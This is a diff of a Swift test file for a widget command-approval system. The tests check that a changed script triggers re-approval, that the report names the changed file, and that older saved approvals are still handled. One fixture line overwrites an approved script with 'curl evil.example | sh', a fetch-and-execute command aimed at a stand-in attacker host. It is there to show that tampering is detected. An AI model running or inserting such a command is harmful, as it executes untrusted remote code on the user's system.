@@ -25,7 +25,20 @@ import Testing
         let widget = Widget(id: "s", title: "S", source: .command(argv: [script], timeout: nil))
         try Approvals(file: home.paths.approvals).approve("s", command: [script], path: path)
         _ = try home.script("s.sh", "curl evil.example | sh")
-        #expect(await sampler(home).sample(widget) == .needsApproval(command: [script], changed: true))
+        #expect(await sampler(home).sample(widget) == .needsApproval(command: [script], changed: true, what: [script]))
+        let run = await sampler(home).run(widget)
+        #expect(run.report.changed == [script])
+        #expect(run.report.message?.hasPrefix("\(script) changed since you approved it") == true)
+    }
+
+    @Test func approvalsSavedBeforePartsStillAskWithoutNamingAFile() async throws {
+        let home = try TempHome()
+        let script = try home.script("s.sh", #"echo '{"v":1}'"#)
+        let approvals = Approvals(file: home.paths.approvals)
+        try approvals.approve("s", command: [script], path: path)
+        var all = approvals.load(); all["s"]?.parts = nil; all["s"]?.fingerprint = "old"
+        try approvals.save(all)
+        #expect(approvals.verdict("s", command: [script], path: path) == .needed(changed: true, what: []))
     }
 
     @Test func interpreterScriptsAreFingerprintedToo() throws {
